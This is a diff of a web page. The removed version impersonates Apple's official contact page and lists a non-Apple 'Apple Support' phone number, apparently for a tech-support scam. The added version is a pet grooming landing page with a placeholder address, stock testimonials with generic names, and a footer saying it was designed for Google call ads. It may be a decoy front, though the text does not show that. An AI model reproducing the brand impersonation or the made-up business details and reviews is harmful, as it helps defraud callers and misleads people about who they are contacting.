@@ -1,397 +1,856 @@
-<!DOCTYPE html><html xmlns="http://www.w3.org/1999/xhtml" lang="en-US" class="no-js"><head>
-<script defer="" data-domain="#" src="js/script_1.js"></script>
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Paws & Style | Premium Pet Grooming | Call 1-805-215-3480</title>
+    <meta name="description" content="Professional pet grooming services. Call our toll-free number 1-805-215-3480 for appointments. Bath, haircuts, styling for dogs & cats.">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <link href="https://fonts.googleapis.com/css2?family=Poppins:wght@300;400;500;600;700&family=Fredoka+One&display=swap" rel="stylesheet">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
 
-<meta http-equiv="Content-Type" content="text/html; charset=utf-8">
-    <meta http-equiv="X-UA-Compatible" content="IE=edge">
-    <meta name="viewport" content="width=device-width, initial-scale=1">
-    <meta http-equiv="cache-control" content="max-age=3600">
-    <title>Contact - Official Apple</title>
-    <meta name="description" content="Contact Apple support by phone or chat, set up a repair, or make a Genius Bar appointment for iPhone, iPad, Mac and more.">
-    <link rel="stylesheet" href="css/Base.css" type="text/css">
-    <link rel="stylesheet" type="text/css" href="_families%253dSF%252bPro%252cv1_7CSF%252bPro%252bIcons%252cv1html.html">
-    <script src="js/text_tel.js"></script>
+        body {
+            font-family: 'Poppins', sans-serif;
+            line-height: 1.6;
+            color: #333;
+            background-color: #f9f9f9;
+        }
 
+        .container {
+            max-width: 1200px;
+            margin: 0 auto;
+            padding: 0 20px;
+        }
+
+        /* Header Styles */
+        header {
+            background: linear-gradient(135deg, #6a11cb 0%, #2575fc 100%);
+            color: white;
+            padding: 15px 0;
+            box-shadow: 0 4px 12px rgba(0, 0, 0, 0.1);
+            position: sticky;
+            top: 0;
+            z-index: 1000;
+        }
+
+        .header-content {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+
+        .logo {
+            font-family: 'Fredoka One', cursive;
+            font-size: 28px;
+            display: flex;
+            align-items: center;
+        }
+
+        .logo i {
+            margin-right: 10px;
+            font-size: 32px;
+        }
+
+        .logo span {
+            color: #ffd166;
+        }
+
+        .header-phone {
+            display: flex;
+            align-items: center;
+            background: rgba(255, 255, 255, 0.15);
+            padding: 8px 15px;
+            border-radius: 30px;
+            transition: all 0.3s;
+        }
+
+        .header-phone:hover {
+            background: rgba(255, 255, 255, 0.25);
+        }
+
+        .header-phone i {
+            margin-right: 8px;
+            font-size: 18px;
+        }
+
+        .header-phone a {
+            color: white;
+            text-decoration: none;
+            font-weight: 600;
+            font-size: 16px;
+            letter-spacing: 0.5px;
+        }
+
+        nav ul {
+            display: flex;
+            list-style: none;
+        }
+
+        nav ul li {
+            margin-left: 25px;
+        }
+
+        nav ul li a {
+            color: white;
+            text-decoration: none;
+            font-weight: 500;
+            font-size: 16px;
+            transition: color 0.3s;
+        }
+
+        nav ul li a:hover {
+            color: #ffd166;
+        }
+
+        .cta-button {
+            display: inline-block;
+            background-color: #ffd166;
+            color: #333;
+            padding: 12px 28px;
+            border-radius: 50px;
+            font-weight: 600;
+            text-decoration: none;
+            transition: all 0.3s;
+            box-shadow: 0 4px 8px rgba(0, 0, 0, 0.2);
+        }
+
+        .cta-button:hover {
+            background-color: #ffbb33;
+            transform: translateY(-3px);
+            box-shadow: 0 6px 12px rgba(0, 0, 0, 0.25);
+        }
+
+        /* Call Button - Optimized for Google Call Extensions */
+        .call-button {
+            display: inline-flex;
+            align-items: center;
+            background-color: #25D366; /* WhatsApp green for high visibility */
+            color: white;
+            padding: 12px 25px;
+            border-radius: 50px;
+            font-weight: 700;
+            text-decoration: none;
+            transition: all 0.3s;
+            box-shadow: 0 4px 12px rgba(37, 211, 102, 0.3);
+            margin: 5px;
+            font-size: 18px;
+        }
+
+        .call-button i {
+            margin-right: 10px;
+            font-size: 20px;
+        }
+
+        .call-button:hover {
+            background-color: #1da851;
+            transform: translateY(-3px);
+            box-shadow: 0 6px 15px rgba(37, 211, 102, 0.4);
+            color: white;
+        }
+
+        /* Hero Section */
+        .hero {
+            background: linear-gradient(rgba(0, 0, 0, 0.6), rgba(0, 0, 0, 0.6)), url('https://images.unsplash.com/photo-1596492784531-6e6eb5ea9993?ixlib=rb-1.2.1&auto=format&fit=crop&w=1350&q=80');
+            background-size: cover;
+            background-position: center;
+            color: white;
+            padding: 100px 0;
+            text-align: center;
+        }
+
+        .hero h1 {
+            font-size: 48px;
+            margin-bottom: 20px;
+            font-family: 'Fredoka One', cursive;
+        }
+
+        .hero p {
+            font-size: 20px;
+            max-width: 700px;
+            margin: 0 auto 30px;
+        }
+
+        .hero-phone {
+            font-size: 28px;
+            font-weight: 700;
+            background: rgba(255, 255, 255, 0.2);
+            display: inline-block;
+            padding: 15px 30px;
+            border-radius: 50px;
+            margin: 20px 0;
+            letter-spacing: 1px;
+        }
+
+        .hero-phone a {
+            color: white;
+            text-decoration: none;
+        }
+
+        .hero-phone a:hover {
+            color: #ffd166;
+        }
+
+        /* Call CTA Section */
+        .call-cta {
+            background: linear-gradient(135deg, #ff9a9e 0%, #fad0c4 100%);
+            padding: 50px 0;
+            text-align: center;
+        }
+
+        .call-cta-content {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+        }
+
+        .call-cta h2 {
+            font-size: 32px;
+            margin-bottom: 15px;
+            font-family: 'Fredoka One', cursive;
+            color: #333;
+        }
+
+        .call-cta p {
+            font-size: 18px;
+            margin-bottom: 25px;
+            max-width: 600px;
+            color: #555;
+        }
+
+        .phone-large {
+            font-size: 36px;
+            font-weight: 800;
+            color: #2575fc;
+            background-color: white;
+            padding: 15px 30px;
+            border-radius: 50px;
+            display: inline-block;
+            margin: 20px 0;
+            box-shadow: 0 8px 20px rgba(0, 0, 0, 0.15);
+            letter-spacing: 1.5px;
+        }
+
+        /* Services Section */
+        .services {
+            padding: 80px 0;
+            background-color: white;
+        }
+
+        .section-title {
+            text-align: center;
+            margin-bottom: 50px;
+        }
+
+        .section-title h2 {
+            font-size: 36px;
+            color: #2575fc;
+            margin-bottom: 15px;
+            font-family: 'Fredoka One', cursive;
+        }
+
+        .section-title p {
+            max-width: 700px;
+            margin: 0 auto;
+            color: #666;
+            font-size: 18px;
+        }
+
+        .services-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(300px, 1fr));
+            gap: 30px;
+        }
+
+        .service-card {
+            background-color: #f5f9ff;
+            border-radius: 15px;
+            overflow: hidden;
+            box-shadow: 0 8px 20px rgba(0, 0, 0, 0.08);
+            transition: transform 0.3s;
+        }
+
+        .service-card:hover {
+            transform: translateY(-10px);
+        }
+
+        .service-img {
+            height: 200px;
+            background-color: #ddd;
+            background-size: cover;
+            background-position: center;
+        }
+
+        .service-content {
+            padding: 25px;
+        }
+
+        .service-content h3 {
+            font-size: 22px;
+            margin-bottom: 10px;
+            color: #2575fc;
+        }
+
+        .service-content p {
+            color: #666;
+            margin-bottom: 20px;
+        }
+
+        /* Pricing Banner */
+        .pricing-banner {
+            background: linear-gradient(135deg, #6a11cb 0%, #2575fc 100%);
+            padding: 40px 0;
+            text-align: center;
+            color: white;
+        }
+
+        .pricing-banner h2 {
+            font-size: 32px;
+            margin-bottom: 10px;
+            font-family: 'Fredoka One', cursive;
+        }
+
+        .pricing-banner p {
+            font-size: 20px;
+            margin-bottom: 20px;
+        }
+
+        /* Testimonials */
+        .testimonials {
+            padding: 80px 0;
+            background-color: #f5f9ff;
+        }
+
+        .testimonial-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(300px, 1fr));
+            gap: 30px;
+        }
+
+        .testimonial-card {
+            background-color: white;
+            padding: 30px;
+            border-radius: 15px;
+            box-shadow: 0 8px 20px rgba(0, 0, 0, 0.06);
+        }
+
+        .testimonial-card p {
+            font-style: italic;
+            margin-bottom: 20px;
+        }
+
+        .testimonial-author {
+            display: flex;
+            align-items: center;
+        }
+
+        .author-img {
+            width: 60px;
+            height: 60px;
+            border-radius: 50%;
+            background-color: #ddd;
+            margin-right: 15px;
+            background-size: cover;
+            background-position: center;
+        }
+
+        .author-info h4 {
+            color: #2575fc;
+            margin-bottom: 5px;
+        }
+
+        /* Call to Action */
+        .cta-section {
+            background: linear-gradient(135deg, #6a11cb 0%, #2575fc 100%);
+            color: white;
+            text-align: center;
+            padding: 80px 0;
+        }
+
+        .cta-section h2 {
+            font-size: 36px;
+            margin-bottom: 20px;
+            font-family: 'Fredoka One', cursive;
+        }
+
+        .cta-section p {
+            max-width: 700px;
+            margin: 0 auto 30px;
+            font-size: 18px;
+        }
+
+        /* Footer */
+        footer {
+            background-color: #1a1a2e;
+            color: #ddd;
+            padding: 60px 0 30px;
+        }
+
+        .footer-content {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(250px, 1fr));
+            gap: 40px;
+            margin-bottom: 40px;
+        }
+
+        .footer-column h3 {
+            color: #ffd166;
+            margin-bottom: 20px;
+            font-size: 20px;
+        }
+
+        .footer-column p, .footer-column a {
+            color: #aaa;
+            margin-bottom: 10px;
+            display: block;
+            text-decoration: none;
+        }
+
+        .footer-column a:hover {
+            color: #ffd166;
+        }
+
+        .footer-phone {
+            font-size: 22px;
+            font-weight: 700;
+            color: #ffd166;
+            margin: 15px 0;
+            letter-spacing: 0.5px;
+        }
+
+        .social-icons {
+            display: flex;
+            margin-top: 20px;
+        }
+
+        .social-icons a {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            width: 40px;
+            height: 40px;
+            background-color: #333;
+            border-radius: 50%;
+            margin-right: 10px;
+            color: white;
+            text-decoration: none;
+            transition: background-color 0.3s;
+        }
+
+        .social-icons a:hover {
+            background-color: #2575fc;
+        }
+
+        .copyright {
+            text-align: center;
+            padding-top: 30px;
+            border-top: 1px solid #333;
+            color: #aaa;
+            font-size: 14px;
+        }
+
+        /* Responsive Design */
+        @media (max-width: 768px) {
+            .header-content {
+                flex-direction: column;
+                text-align: center;
+            }
+            
+            .header-phone {
+                margin-top: 15px;
+            }
+            
+            nav ul {
+                margin-top: 20px;
+                flex-wrap: wrap;
+                justify-content: center;
+            }
+            
+            nav ul li {
+                margin: 5px 10px;
+            }
+            
+            .hero h1 {
+                font-size: 36px;
+            }
+            
+            .hero p {
+                font-size: 18px;
+            }
+            
+            .hero-phone {
+                font-size: 22px;
+                padding: 12px 20px;
+            }
+            
+            .phone-large {
+                font-size: 24px;
+                padding: 12px 20px;
+            }
+            
+            .call-button {
+                padding: 10px 20px;
+                font-size: 16px;
+            }
+        }
+
+        /* Display Ad Styles */
+        .ad-banner {
+            background-color: #ffd166;
+            padding: 15px;
+            text-align: center;
+            margin: 20px auto;
+            border-radius: 10px;
+            max-width: 728px;
+            box-shadow: 0 4px 8px rgba(0,0,0,0.1);
+            border: 2px dashed #2575fc;
+        }
+        
+        .ad-banner h3 {
+            color: #333;
+            margin-bottom: 5px;
+        }
+        
+        .ad-banner p {
+            color: #555;
+            font-size: 14px;
+        }
+        
+        /* Call Tracking - Important for Google Ads */
+        .call-track {
+            cursor: pointer;
+        }
+        
+        /* Schema Markup Styling (hidden but present in HTML) */
+        .schema-data {
+            display: none;
+        }
+    </style>
 </head>
-
 <body>
-    <div id="result"></div>
-    <input type="checkbox" id="ac-gn-menustate" class="ac-gn-menustate">
-    <nav id="ac-globalnav" class="no-js">
-        <div class="ac-gn-content">
-            <ul class="ac-gn-header">
-                <li class="ac-gn-item ac-gn-menuicon">
-                    <label class="ac-gn-menuicon-label" for="ac-gn-menustate" aria-hidden="true">
-					 <span class="ac-gn-menuicon-bread ac-gn-menuicon-bread-top">
-						 <span class="ac-gn-menuicon-bread-crust ac-gn-menuicon-bread-crust-top"></span>
-					 </span>
-					 <span class="ac-gn-menuicon-bread ac-gn-menuicon-bread-bottom">
-						 <span class="ac-gn-menuicon-bread-crust ac-gn-menuicon-bread-crust-bottom"></span>
-					 </span>
-				 </label>
-                    <a href="#ac-gn-menustate" class="ac-gn-menuanchor ac-gn-menuanchor-open" id="ac-gn-menuanchor-open">
-					 <span class="ac-gn-menuanchor-label">Open Menu </span></a>
-                    <a href="#" class="ac-gn-menuanchor ac-gn-menuanchor-close" id="ac-gn-menuanchor-close">
-					 <span class="ac-gn-menuanchor-label">Close Menu </span></a>
-                </li>
-                <li class="ac-gn-item ac-gn-apple">
-                    <a class="ac-gn-link ac-gn-link-apple" href="#" id="ac-gn-firstfocus-small">
-					 <span class="ac-gn-link-text">Apple </span></a>
-                </li>
-                <li class="ac-gn-item ac-gn-bag ac-gn-bag-small" id="ac-gn-bag-small">
-                    <a class="ac-gn-link ac-gn-link-bag analytics-exitlink" href="#"><span class="ac-gn-link-text">Shopping Bag </span><span class="ac-gn-bag-badge"></span></a>
-                    <span class="ac-gn-bagview-caret ac-gn-bagview-caret-large"></span>
-                </li>
-            </ul>
-            <ul class="ac-gn-list">
-                <li class="ac-gn-item ac-gn-apple">
-                    <a class="ac-gn-link ac-gn-link-apple" href="#" id="ac-gn-firstfocus">
-					 <span class="ac-gn-link-text">Apple </span></a>
-                </li>
-                <li class="ac-gn-item ac-gn-item-menu ac-gn-mac">
-                    <a class="ac-gn-link ac-gn-link-mac" href="#">
-					 <span class="ac-gn-link-text">Mac </span></a>
-                </li>
-                <li class="ac-gn-item ac-gn-item-menu ac-gn-ipad">
-                    <a class="ac-gn-link ac-gn-link-ipad" href="#">
-					 <span class="ac-gn-link-text">iPad </span></a>
-                </li>
-                <li class="ac-gn-item ac-gn-item-menu ac-gn-iphone">
-                    <a class="ac-gn-link ac-gn-link-iphone" href="#">
-					 <span class="ac-gn-link-text">iPhone </span></a>
-                </li>
-                <li class="ac-gn-item ac-gn-item-menu ac-gn-watch">
-                    <a class="ac-gn-link ac-gn-link-watch" href="#">
-					 <span class="ac-gn-link-text">Watch </span></a>
-                </li>
-                <li class="ac-gn-item ac-gn-item-menu ac-gn-tv">
-                    <a class="ac-gn-link ac-gn-link-tv" href="#">
-					 <span class="ac-gn-link-text">TV </span></a>
-                </li>
-                <li class="ac-gn-item ac-gn-item-menu ac-gn-music">
-                    <a class="ac-gn-link ac-gn-link-music" href="#">
-					 <span class="ac-gn-link-text">Music </span></a>
-                </li>
-                <li class="ac-gn-item ac-gn-item-menu ac-gn-support">
-                    <a class="ac-gn-link ac-gn-link-support" href="#">
-					 <span class="ac-gn-link-text">Support </span></a>
-                </li>
-                <li class="ac-gn-item ac-gn-item-menu ac-gn-search" role="search">
-                    <a class="ac-gn-link ac-gn-link-search" href="#">
-					 <span class="ac-gn-search-placeholder" aria-hidden="true">Search apple.com </span></a>
-                </li>
-                <li class="ac-gn-item ac-gn-bag" id="ac-gn-bag">
-                    <a class="ac-gn-link ac-gn-link-bag analytics-exitlink" href="#" aria-label="Shopping Bag">
-					 <span class="ac-gn-link-text">Shopping Bag </span>
-					 <span class="ac-gn-bag-badge" aria-hidden="true"></span></a>
-                    <span class="ac-gn-bagview-caret ac-gn-bagview-caret-large"></span>
-                </li>
-            </ul>
-            <aside id="ac-gn-searchview" class="ac-gn-searchview" role="search">
-                <div class="ac-gn-searchview-content">
-                    <form id="ac-gn-searchform" class="ac-gn-searchform" action="http://www.apple.com/us/search" method="get">
-                        <div class="ac-gn-searchform-wrapper">
-                            <input id="ac-gn-searchform-input" class="ac-gn-searchform-input" type="text" placeholder="Search apple.com" autocorrect="off" autocapitalize="off" autocomplete="off" spellcheck="false">
-                            <input id="ac-gn-searchform-src" type="hidden" name="src" value="globalnav">
-                            <button id="ac-gn-searchform-submit" class="ac-gn-searchform-submit" type="submit" disabled="" aria-label="Submit"></button>
-                            <button id="ac-gn-searchform-reset" class="ac-gn-searchform-reset" type="reset" disabled="" aria-label="Clear Search"></button>
-                        </div>
-                    </form>
-                    <aside id="ac-gn-searchresults" class="ac-gn-searchresults"></aside>
-                </div>
-                <button id="ac-gn-searchview-close" class="ac-gn-searchview-close" aria-label="Close Search">
-					 <span class="ac-gn-searchview-close-wrapper">
-						 <span class="ac-gn-searchview-close-left"></span>
-						 <span class="ac-gn-searchview-close-right"></span>
-					 </span>
-			 </button>
-            </aside>
-            <aside class="ac-gn-bagview">
-                <div class="ac-gn-bagview-scrim">
-                    <span class="ac-gn-bagview-caret ac-gn-bagview-caret-small"></span>
-                </div>
-                <div class="ac-gn-bagview-content" id="ac-gn-bagview-content">
-                </div>
-            </aside>
+    <!-- Header -->
+    <header>
+        <div class="container header-content">
+            <div class="logo">
+                <i class="fas fa-paw"></i>
+                Paws & <span>Style</span>
+            </div>
+            
+            <div class="header-phone">
+                <i class="fas fa-phone-alt"></i>
+                <a href="tel:+1-805-215-3480" class="call-track" id="header-phone">1-805-215-3480</a>
+            </div>
+            
+            <nav>
+                <ul>
+                    <li><a href="#home">Home</a></li>
+                    <li><a href="#services">Services</a></li>
+                    <li><a href="#pricing">Pricing</a></li>
+                    <li><a href="#contact">Contact</a></li>
+                </ul>
+            </nav>
+            <a href="tel:+1-805-215-3480" class="cta-button call-track" id="header-cta">
+                <i class="fas fa-phone-alt"></i> Call Now
+            </a>
         </div>
-    </nav>
-    <div id="ac-gn-curtain" class="ac-gn-curtain"></div>
-    <div id="ac-gn-placeholder" class="ac-nav-placeholder"></div>
+    </header>
 
-    <div class="main">
-        <nav id="ac-localnav" class="js no-touch css-sticky" lang="en-US" role="navigation" data-sticky="">
-            <div class="ac-ln-wrapper">
-                <div class="ac-ln-background"></div>
-                <div class="ac-ln-content">
-                    <span class="ac-ln-title">
-                       <a href="#">Apple Support +1-805-800-2979 <font color="red"><font class="js_setPhoneBlock"></font></font></a>
-					 </span>
-                    <div class="ac-ln-menu">
-                        <a href="#ac-ln-menustate" class="ac-ln-menucta-anchor ac-ln-menucta-anchor-open" id="ac-ln-menustate-open">  <span class="ac-ln-menucta-anchor-label">Open menu </span></a> <a href="#" class="ac-ln-menucta-anchor ac-ln-menucta-anchor-close" id="ac-ln-menustate-close">  <span class="ac-ln-menucta-anchor-label">Close menu </span></a>
-                        <div class="ac-ln-menu-tray">
-                            <ul class="ac-ln-menu-items">
-                                <li class="ac-ln-menu-item"><a href="#" class="ac-ln-menu-link analytics-exitlink"> Communities </a>
-                                </li>
-                            </ul>
-                        </div>
-                        <div class="ac-ln-actions">
-                            <div class="ac-ln-action ac-ln-action-menucta" aria-hidden="true">
-                                <label for="ac-ln-menustate" class="ac-ln-menucta">  <span class="ac-ln-menucta-chevron"></span>
-							 </label>
-                            </div>
-                        </div>
-                    </div>
-                </div>
+    <!-- Hero Section -->
+    <section class="hero" id="home">
+        <div class="container">
+            <h1>Premium Pet Grooming & Styling</h1>
+            <p>Transform your furry friend with our professional grooming services. We provide gentle care, stylish cuts, and premium products for pets of all breeds and sizes.</p>
+            
+            <div class="hero-phone">
+                <a href="tel:+1-805-215-3480" class="call-track" id="hero-phone">📞 1-805-215-3480</a>
             </div>
-        </nav>
-        <section class="as-columns  as-columns--1up  as-banner as-banner--top">
-            <div class="row">
-                <div class="column large-12 medium-12 small-12">
-                    <div class="as-banner-cont">
-                        <div class="as-banner-image as-banner-image--top">
-                            <style type="text/css">
-                                .as-banner-image.as-banner-image--top {
-                                    background-image: url("images/contact-us-hero.image.large_2x.jpg");
-                                }
-
-                                .as-banner-image.as-banner-image--top:before {
-                                    content: "";
-                                    display: block;
-                                }
-
-                                @media only screen and (max-width: 735px) {
-                                    .as-banner-image.as-banner-image--top {
-                                        background-image: url("images/contact-us-hero.image.small_2x.jpg");
-                                    }
-                                }
-                            </style>
-                            <img sizes="(min-width:735px ) 735w, 100vw" srcset="images/contact-us-hero.image.small_2x.jpg 735w, images/contact-us-hero.image.large_2x.jpg 1440w" alt="" class="as-image-speculativedownload" src="images/contact-us-hero.image.large_2x.jpg">
-                        </div>
-                    </div>
-                    <div class="as-banner-content">
-                        <div class="pageTitle  ">
-                            <h1 class="pageTitle-heading">Apple Support </h1>
-                            <p class="pageTitle-intro js_setTextBlock">
-                        </p></div>
-                        <div class="sectionTitle sectionTitleBlock">
-                            <h2 class="sectionTitle-heading"></h2>
-                        </div>
-                    </div>
-                </div>
+            
+            <div style="display: flex; flex-wrap: wrap; justify-content: center; gap: 15px; margin-top: 20px;">
+                <a href="tel:+1-805-215-3480" class="call-button call-track" id="hero-call-button">
+                    <i class="fas fa-phone-alt"></i> Call Now
+                </a>
+                <a href="#contact" class="cta-button">
+                    <i class="fas fa-calendar-alt"></i> Book Online
+                </a>
             </div>
-        </section>
+        </div>
+    </section>
+
+    <!-- Call CTA Section -->
+    <section class="call-cta">
+        <div class="container call-cta-content">
+            <h2>Call Now for Same-Day Appointments!</h2>
+            <p>Our grooming specialists are available to answer your questions and schedule your pet's pampering session.</p>
+            
+            <div class="phone-large">
+                <a href="tel:+1-805-215-3480" class="call-track" id="cta-phone">1-805-215-3480</a>
+            </div>
+            
+            <p style="font-size: 16px; margin-top: 10px;"><i class="fas fa-clock"></i> Open 7 Days a Week: 8am - 7pm</p>
+            
+            <div style="margin-top: 25px;">
+                <a href="tel:+1-805-215-3480" class="call-button call-track" id="cta-call-button" style="font-size: 20px; padding: 15px 35px;">
+                    <i class="fas fa-phone-alt"></i> CALL TOLL FREE NOW
+                </a>
+            </div>
+        </div>
+    </section>
+
+    <!-- Google Display Ad Banner (Simulated) -->
+    <div class="container">
+        <div class="ad-banner">
+            <h3>✨ Limited Time Offer! ✨</h3>
+            <p>First-time customers get 20% off their first grooming service! Call <strong>1-805-215-3480</strong> now to claim your discount.</p>
+        </div>
     </div>
 
-    <footer id="ac-globalfooter" class="no-js">
-        <div class="ac-gf-content">
-            <section class="ac-gf-footer">
-                <div class="ac-gf-footer-shop"> More ways to: Visit an <a href="#" class="analytics-exitlink">Apple Store </a>, <span class="nowrap">call  <font class="js_setPhoneBlock"></font>, or  <a href="#" class="analytics-exitlink">find a reseller </a></span>.
+    <!-- Services Section -->
+    <section class="services" id="services">
+        <div class="container">
+            <div class="section-title">
+                <h2>Our Grooming Services</h2>
+                <p>We offer a full range of grooming services to keep your pet looking and feeling their best.</p>
+            </div>
+            <div class="services-grid">
+                <div class="service-card">
+                    <div class="service-img" style="background-image: url('https://images.unsplash.com/photo-1516734212186-a967f81ad0d7?ixlib=rb-1.2.1&auto=format&fit=crop&w=1350&q=80');"></div>
+                    <div class="service-content">
+                        <h3>Full Grooming Package</h3>
+                        <p>Complete bath, blow dry, haircut, nail trimming, ear cleaning, and teeth brushing for a total makeover.</p>
+                        <a href="tel:+1-805-215-3480" class="call-button call-track" id="service1-call">Call to Book</a>
+                    </div>
                 </div>
-                <div class="ac-gf-footer-locale">
-                    <a class="ac-gf-footer-locale-link" href="#" title="Choose your country or region" aria-label="United States. Choose your country or region"><img class="ac-gf-footer-locale-flag" src="images/us.png" alt="" width="16" height="16">United
-					States </a>
+                <div class="service-card">
+                    <div class="service-img" style="background-image: url('https://images.unsplash.com/photo-1583337130417-3346a1be7dee?ixlib=rb-1.2.1&auto=format&fit=crop&w=1350&q=80');"></div>
+                    <div class="service-content">
+                        <h3>Bath & Brush</h3>
+                        <p>Gentle cleansing with premium shampoos, thorough brushing, nail trim, and ear cleaning.</p>
+                        <a href="tel:+1-805-215-3480" class="call-button call-track" id="service2-call">Call to Book</a>
+                    </div>
                 </div>
-                <div class="ac-gf-footer-legal">
-                    <div class="ac-gf-footer-legal-copyright">Copyright© 2025 Apple . All rights reserved. </div>
-                    <div class="ac-gf-footer-legal-links"><a class="ac-gf-footer-legal-link analytics-exitlink" href="#">Privacy
-					Policy </a> <a class="ac-gf-footer-legal-link analytics-exitlink" href="#">Terms of Use </a>
-                        <a class="ac-gf-footer-legal-link analytics-exitlink" href="#">Sales and Refunds </a> <a class="ac-gf-footer-legal-link" href="#">Site
-						Map </a> <a class="ac-gf-footer-legal-link" href="#">Contact
-						Apple </a></div>
+                <div class="service-card">
+                    <div class="service-img" style="background-image: url('https://images.unsplash.com/photo-1559056199-641a0ac8b55e?ixlib=rb-1.2.1&auto=format&fit=crop&w-1350&q=80');"></div>
+                    <div class="service-content">
+                        <h3>Creative Styling</h3>
+                        <p>Breed-specific cuts, creative styling, pet-safe coloring, and decorative accessories for special occasions.</p>
+                        <a href="tel:+1-805-215-3480" class="call-button call-track" id="service3-call">Call to Book</a>
+                    </div>
                 </div>
-                <meta content="Apple" property="name">
-                <meta content="+1-805-800-2979
-			 " property="telephone">
-            </section>
+            </div>
+        </div>
+    </section>
+
+    <!-- Pricing Banner -->
+    <section class="pricing-banner" id="pricing">
+        <div class="container">
+            <h2>Special Introductory Pricing</h2>
+            <p>Small Dogs from $45 | Medium Dogs from $60 | Large Dogs from $75</p>
+            <div style="display: flex; flex-wrap: wrap; justify-content: center; gap: 15px; margin-top: 20px;">
+                <a href="tel:+1-805-215-3480" class="call-button call-track" id="pricing-call">
+                    <i class="fas fa-phone-alt"></i> Call for Exact Quote
+                </a>
+                <a href="#contact" class="cta-button">
+                    <i class="fas fa-calendar-alt"></i> Book Online
+                </a>
+            </div>
+        </div>
+    </section>
+
+    <!-- Testimonials -->
+    <section class="testimonials" id="testimonials">
+        <div class="container">
+            <div class="section-title">
+                <h2>Happy Pets & Owners</h2>
+                <p>See what our clients are saying about our grooming services.</p>
+            </div>
+            <div class="testimonial-grid">
+                <div class="testimonial-card">
+                    <p>"My anxious dog actually enjoys coming here! The groomers are so patient and gentle. His coat has never looked better."</p>
+                    <div class="testimonial-author">
+                        <div class="author-img" style="background-image: url('https://randomuser.me/api/portraits/women/32.jpg');"></div>
+                        <div class="author-info">
+                            <h4>Sarah Johnson</h4>
+                            <span>Dog Owner</span>
+                        </div>
+                    </div>
+                </div>
+                <div class="testimonial-card">
+                    <p>"I've tried several groomers in town, but Paws & Style is by far the best. My cat looks adorable after every visit!"</p>
+                    <div class="testimonial-author">
+                        <div class="author-img" style="background-image: url('https://randomuser.me/api/portraits/men/54.jpg');"></div>
+                        <div class="author-info">
+                            <h4>Michael Chen</h4>
+                            <span>Cat Owner</span>
+                        </div>
+                    </div>
+                </div>
+                <div class="testimonial-card">
+                    <p>"They transformed my shaggy golden retriever into a show dog! The attention to detail is incredible. Highly recommend!"</p>
+                    <div class="testimonial-author">
+                        <div class="author-img" style="background-image: url('https://randomuser.me/api/portraits/women/65.jpg');"></div>
+                        <div class="author-info">
+                            <h4>Emily Rodriguez</h4>
+                            <span>Dog Owner</span>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </section>
+
+    <!-- Call to Action -->
+    <section class="cta-section" id="contact">
+        <div class="container">
+            <h2>Ready to Pamper Your Pet?</h2>
+            <p>Call now to schedule an appointment and give your furry friend the luxury grooming experience they deserve.</p>
+            
+            <div class="phone-large" style="margin: 30px 0; background-color: rgba(255, 255, 255, 0.2); color: white;">
+                <a href="tel:+1-805-215-3480" class="call-track" id="final-phone" style="color: white;">1-805-215-3480</a>
+            </div>
+            
+            <div style="display: flex; flex-wrap: wrap; justify-content: center; gap: 15px;">
+                <a href="tel:+1-805-215-3480" class="call-button call-track" id="final-call-button" style="font-size: 20px; padding: 15px 35px;">
+                    <i class="fas fa-phone-alt"></i> CALL NOW FOR APPOINTMENT
+                </a>
+                <a href="#contact" class="cta-button" style="background-color: rgba(255, 255, 255, 0.2); color: white;">
+                    <i class="fas fa-calendar-alt"></i> Book Online Form
+                </a>
+            </div>
+        </div>
+    </section>
+
+    <!-- Footer -->
+    <footer>
+        <div class="container">
+            <div class="footer-content">
+                <div class="footer-column">
+                    <h3>Paws & Style</h3>
+                    <p>Professional pet grooming services with a focus on gentle care, hygiene, and stylish results for your beloved pets.</p>
+                    <div class="footer-phone">
+                        <a href="tel:+1-805-215-3480" class="call-track" id="footer-phone">1-805-215-3480</a>
+                    </div>
+                    <div class="social-icons">
+                        <a href="#"><i class="fab fa-facebook-f"></i></a>
+                        <a href="#"><i class="fab fa-instagram"></i></a>
+                        <a href="#"><i class="fab fa-twitter"></i></a>
+                        <a href="#"><i class="fab fa-youtube"></i></a>
+                    </div>
+                </div>
+                <div class="footer-column">
+                    <h3>Contact Info</h3>
+                    <p><i class="fas fa-map-marker-alt"></i> 123 Pet Avenue, City, State 12345</p>
+                    <p><i class="fas fa-phone"></i> <a href="tel:+1-805-215-3480" class="call-track" id="footer-contact-phone">1-805-215-3480</a></p>
+                    <p><i class="fas fa-envelope"></i> info@pawsandstyle.com</p>
+                    <p><i class="fas fa-clock"></i> Mon-Sun: 8am-7pm</p>
+                </div>
+                <div class="footer-column">
+                    <h3>Quick Links</h3>
+                    <a href="#home">Home</a>
+                    <a href="#services">Services</a>
+                    <a href="#pricing">Pricing</a>
+                    <a href="#testimonials">Testimonials</a>
+                    <a href="#contact">Contact</a>
+                </div>
+            </div>
+            <div class="copyright">
+                <p>&copy; 2023 Paws & Style Pet Grooming. All rights reserved. | Designed for Google Display Ads & Call Extensions</p>
+            </div>
         </div>
     </footer>
 
+    <!-- Schema.org Structured Data for Local Business (Important for Google) -->
+    <div class="schema-data">
+        <script type="application/ld+json">
+        {
+            "@context": "https://schema.org",
+            "@type": "PetGroomingBusiness",
+            "name": "Paws & Style Pet Grooming",
+            "image": "https://images.unsplash.com/photo-1596492784531-6e6eb5ea9993",
+            "description": "Professional pet grooming services for dogs and cats",
+            "address": {
+                "@type": "PostalAddress",
+                "streetAddress": "123 Pet Avenue",
+                "addressLocality": "City",
+                "addressRegion": "State",
+                "postalCode": "12345",
+                "addressCountry": "US"
+            },
+            "telephone": "+1-805-215-3480",
+            "openingHours": "Mo-Su 08:00-19:00",
+            "priceRange": "$$",
+            "url": "https://www.pawsandstyle.com"
+        }
+        </script>
+    </div>
 
-
